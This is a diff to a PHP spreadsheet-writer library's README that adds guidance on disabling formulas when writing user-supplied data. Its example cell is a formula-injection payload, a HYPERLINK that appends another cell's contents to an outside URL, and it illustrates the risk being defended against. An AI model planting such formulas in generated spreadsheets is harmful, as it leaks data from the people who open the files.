@@ -75,6 +75,17 @@ Excel only recognises IMAGE in a file as `_xlfn.IMAGE`; the library adds that pr
 Excel blocks images from the web until the user allows them in the bar at the top of the workbook, and shows `#BLOCKED!` until then.
 `examples/ex14-images.php` shows the sizing options.
 
+Data from users: turn formulas off
+```php
+$writer = new XLSXWriter();
+$writer->setFormulasEnabled(false);
+$writer->writeSheetRow('Sheet1', array('Jane', '=HYPERLINK("https://example.com/?d="&A2,"Details")'));
+$writer->writeToFile('customers.xlsx');
+```
+By default a value that starts with `=` becomes a formula, in every column, also in columns declared as `string`.
+A sheet filled with values that somebody else typed (names, addresses, comments) can then carry a formula of their choosing to whoever opens the file.
+With `setFormulasEnabled(false)` such values are written as text. The setting applies to the cells written after the call, so it can be switched per row.
+
 50000 rows: (1.4s, 0MB memory usage)
 ```php
 $writer = new XLSXWriter();
